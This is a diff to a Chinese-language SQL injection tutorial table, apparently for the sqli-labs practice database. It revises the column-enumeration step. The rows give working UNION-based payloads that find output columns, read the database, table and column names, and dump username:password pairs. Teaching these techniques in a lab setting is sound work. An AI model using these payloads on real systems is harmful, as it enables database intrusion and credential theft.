@@ -44,7 +44,7 @@
 | 5 | 找回显位 | `-1' union select 1,2,3 --+` | username=2,password=3 | -1本身是没有输出结果的，但是union拼接上去一行123，此时输出的就是这一行的第二第三列，为2和3 |
 | 6 | 查库名 | `-1' union select 1,database(),3 --+` | security,3 | 前半部分逻辑与123一样，但是select会使函数优先执行一遍，所以这里会显示数据库名 |
 | 7 | 查表名 | `-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database() --+ | emails,uagents,referers,users | security库里的四张表名 |
-| 8 | 查列名 | `-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_name='users' --+ | USER,PASSWORD_ERRORS,PASSWORD_EXPIRATION_TIME,USER,CURRENT_CONNECTIONS,TOTAL_CONNECTIONS,id,username,password | 九个结果只有三个是需要的，原因后面会提 |
+| 8 | 查列名 | `-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database() and table_name='users' --+` | id,username,password | 限定在当前库后只返回 users 表的三列；不加 `table_schema=database()` 会把另外两张同名表一起查出来 |
 | 9 | 取数据 |` -1' union select 1,group_concat(username,0x3a,password),3 from users --+ | 13组账号与密码 | 0x3a是冒号的十六进制写法，使得输出结果为账号：密码的格式 |
 
 ## 4. 原理解释
